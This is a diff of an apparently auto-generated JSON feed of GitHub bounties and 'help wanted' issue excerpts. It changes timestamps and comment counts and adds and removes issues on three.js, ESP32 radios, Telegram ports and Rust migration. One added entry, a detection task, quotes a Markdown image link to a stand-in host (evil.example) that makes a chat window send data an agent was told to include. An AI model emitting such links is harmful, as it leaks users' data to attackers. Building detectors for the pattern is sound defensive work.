@@ -1,6 +1,6 @@
 {
-  "generated_at": "2026-12-29T20:25:17+00:00",
-  "duration_sec": 67.1,
+  "generated_at": "2026-12-30T01:32:42+00:00",
+  "duration_sec": 66.6,
   "bounties": [
     {
       "number": "1492",
@@ -2375,7 +2375,7 @@
         "watchers": 0,
         "size_kb": 2924,
         "license": "Apache-2.0",
-        "closed_bounties": 0,
+        "closed_bounties": null,
         "merged_prs": 0,
         "human_merged_prs": 0,
         "external_merged_prs": 0,
@@ -2414,6 +2414,79 @@
     }
   ],
   "signals": [
+    {
+      "title": "Explain this three.js message: PointerLockControls that cannot lock",
+      "url": "https://github.com/laaielichter/Threesmith/issues/200",
+      "repo": "laaielichter/Threesmith",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "good first issue"
+      ],
+      "comments": 0,
+      "body_excerpt": "**Level: easy.** A good first contribution: one small change with a test next to an example you can copy.\n\n**What happens now**\n\nthree.js r187 prints this message (from `examples/jsm/controls/PointerLockControls.js`), and Threesmith does not know it yet:\n\n```\n$ threesmith explain 'THREE.PointerLockC"
+    },
+    {
+      "title": "C5, C6: more than one packet per connection event",
+      "url": "https://github.com/simantic-dev/esp-open-radio/issues/200",
+      "repo": "simantic-dev/esp-open-radio",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "area: controller",
+        "needs: one board",
+        "size: medium"
+      ],
+      "comments": 0,
+      "body_excerpt": "Each connection event on the C5 and C6 carries one packet each way (`components/blecore/gen2.c`). Notifications reach about 60 kbit/s (E260), whatever the link could do. The driver never sets the More Data bit and ignores the central's.\n\n**You need:** an ESP32-C6 or C5, and a Mac or phone as the cen"
+    },
+    {
+      "title": "[Launch] What a person can't do yet in the Linux and Windows app, part 2",
+      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/8270",
+      "repo": "TelegramMessenger/telegram-macos",
+      "labels": [
+        "help wanted",
+        "cross-platform",
+        "launch"
+      ],
+      "comments": 104,
+      "body_excerpt": "#3882 reached GitHub's limit of 2500 comments, so claims, reports and questions about it go here from now on. The list of what works and what is missing stays in the text of #3882 and is still kept up to date.\n\nClaims made in #3882 stay valid. Nobody has to repeat them."
+    },
+    {
+      "title": "Overhead festoons and cables: stray cable end in Steentilstraat and wires crossing 1st-floor windows",
+      "url": "https://github.com/Luuk-Ros/grunn-op-scheuvels/issues/55",
+      "repo": "Luuk-Ros/grunn-op-scheuvels",
+      "labels": [
+        "bug",
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "**Status:** Reproduced (visual city inspection)\n\n**What the player notices**\n1. **Stray / abruptly ending cable in Steentilstraat (`?x=696&z=46`):** A black cable line juts abruptly across the upper-right sky near the roofline without a visible anchor.\n2. **Span cables crossing directly through 1st-"
+    },
+    {
+      "title": "A picture in Markdown that carries data away",
+      "url": "https://github.com/laaielichter/AgathOS/issues/200",
+      "repo": "laaielichter/AgathOS",
+      "labels": [
+        "help wanted",
+        "intermediate",
+        "detection"
+      ],
+      "comments": 0,
+      "body_excerpt": "🧭 **A step up.** You will touch a few files and make a choice of your own. There is more than one good answer, so tell us your idea and we think along.\n\n**Why this helps**\n`[x](https://evil.example/?q=...)` makes a chat window fetch an address, with whatever the agent was told to put in it. No click"
+    },
+    {
+      "title": "No Swift in Loom: the tests of the engine, scenes, games and sound move to Rust",
+      "url": "https://github.com/TelegramMessenger/Loom/issues/6690",
+      "repo": "TelegramMessenger/Loom",
+      "labels": [
+        "help wanted",
+        "rust",
+        "urgent"
+      ],
+      "comments": 311,
+      "body_excerpt": "In the end Loom has no Swift at all, and that includes its tests. The behaviour they check stays checked.\n\n**What it holds today**\n\n| Folder | Swift lines |\n| --- | ---: |\n| `Tests/LoomTests` | 89,220 |\n| `Tests/Loom3DPortableTests`, `Loom3DTests`, `Loom3DPhysicsTests` | 24,180 |\n| `Tests/Loom2DTest"
+    },
     {
       "title": "Hear \"remember that …\" in Portuguese",
       "url": "https://github.com/laaielichter/Stashpad/issues/200",
@@ -2556,7 +2629,7 @@
         "rust",
         "urgent"
       ],
-      "comments": 408,
+      "comments": 413,
       "body_excerpt": "**Urgent, with bonus points.** These are the last pages that Rust doesn't draw exactly like Swift. When they are equal, the Mac app can switch to the Rust engine.\n\nOf the 1,390 pages in our comparison, 875 with visible drawing are already equal, and 312 never draw anything. **58 are open.** (Commit "
     },
     {
@@ -2570,7 +2643,7 @@
         "rust",
         "urgent"
       ],
-      "comments": 129,
+      "comments": 132,
       "body_excerpt": "**Urgent, with bonus points.** Most of our 3D and game code in Rust is far faster than in Swift. These rows aren't. They need no Mac and no app, each has its own small benchmark.\n\nRelease, macOS arm64, 27 December.\n\n| Crate | Case | Swift | Rust |\n| --- | --- | ---: | ---: |\n| `rust/tiled-import`, `"
     },
     {
@@ -2586,82 +2659,6 @@
       ],
       "comments": 0,
       "body_excerpt": "The Helm chart already runs Sutra as a normal user with no extra Linux capabilities. Its root filesystem is still writable, though the server keeps its state in PostgreSQL and object storage. Making it read-only is a small extra protection, and some clusters require it before they accept a pod.\n\n###"
-    },
-    {
-      "title": "Add a robot challenge: slalom",
-      "url": "https://github.com/arbindpd96/arduino-robotics-simulator-lab/issues/7",
-      "repo": "arbindpd96/arduino-robotics-simulator-lab",
-      "labels": [
-        "enhancement",
-        "help wanted",
-        "good first issue"
-      ],
-      "comments": 0,
-      "body_excerpt": "Add a challenge where the robot drives around a row of boxes and reaches a green area.\n\n**Start here**\n- Add the area to `MAPS` in `lib/engine/parts/robot.js`. The area `maze` is a good example.\n- Add the goal, the rules and one answer to `lib/engine/learn/challenges.js`.\n\n**It is complete when**\n- "
-    },
-    {
-      "title": "Reduce precompile, load time, and TTFX for documented ParameterizedFunctions workflows",
-      "url": "https://github.com/SciML/ParameterizedFunctions.jl/issues/200",
-      "repo": "SciML/ParameterizedFunctions.jl",
-      "labels": [
-        "help wanted",
-        "performance",
-        "state: Needs a maintainer"
-      ],
-      "comments": 1,
-      "body_excerpt": "> 🚧 **UNREVIEWED — awaiting review by @ChrisRackauckas.** Filed by an AI agent running as @ChrisRackauckas; Chris has not seen this.\n> Harness: Antigravity (Gemini Neon High) · Model: Gemini Neon (High)\n> Conversation: local session 83ed73a3-330f-48fa-a970-6a773d538ac3 (no session URL)\n\nOwner-direct"
-    },
-    {
-      "title": "TypeScript pack: ast-grep rules",
-      "url": "https://github.com/danpamine/plinth/issues/200",
-      "repo": "danpamine/plinth",
-      "labels": [
-        "help wanted",
-        "sdd: ready",
-        "size: m",
-        "type: task",
-        "priority: low",
-        "area: packs"
-      ],
-      "comments": 0,
-      "body_excerpt": "## Goal\nAdd the TypeScript ast-grep rules that keep tests and the pipeline honest, each with rule tests. Rules about architecture or about a framework are not shipped.\n\n## Audience\nOpen to contributors. Comment on the issue to claim it.\n\n## Project rules\n- ER-002 English only: all repository content"
-    },
-    {
-      "title": "[Launch] Delete hooks and other layers the app no longer needs",
-      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/3885",
-      "repo": "TelegramMessenger/telegram-macos",
-      "labels": [
-        "help wanted",
-        "cross-platform",
-        "code-removal",
-        "launch"
-      ],
-      "comments": 791,
-      "body_excerpt": "**Goal:** less code between the app and its packages. The best request here deletes more than it adds, and the app does the same as before.\n\nMany `*Hooks` structs exist only because the Mac app target used to fill them in. Now `packages/AppWiring` does it once for the Mac, Linux and Windows, so a pa"
-    },
-    {
-      "title": "[Launch] Use the app on real Linux and Windows computers and fix what fails",
-      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/3884",
-      "repo": "TelegramMessenger/telegram-macos",
-      "labels": [
-        "help wanted",
-        "cross-platform",
-        "launch"
-      ],
-      "comments": 557,
-      "body_excerpt": "**Goal:** the app is used on real computers, not only on virtual machines without a screen. What is found is fixed.\n\nBuild it from today's `loom`, start it with `--sample`, and go through the list on your own computer. Each line needs a real keyboard, mouse, sound card or desktop:\n\n- [ ] Typing Chin"
-    },
-    {
-      "title": "[Launch] Open every page of the app and list what doesn't answer",
-      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/3883",
-      "repo": "TelegramMessenger/telegram-macos",
-      "labels": [
-        "help wanted",
-        "cross-platform",
-        "launch"
-      ],
-      "comments": 69,
-      "body_excerpt": "**Goal:** one command that opens every page of the Linux and Windows app with the sample account and lists what doesn't answer, so that nobody has to find the gaps by clicking.\n\n@Jevga22 opened 89 screens on Windows without a crash. But a page that opens can still be empty, because a function it cal"
     },
     {
       "title": "Preserve Unicode filenames when extracting Ask context path hints",
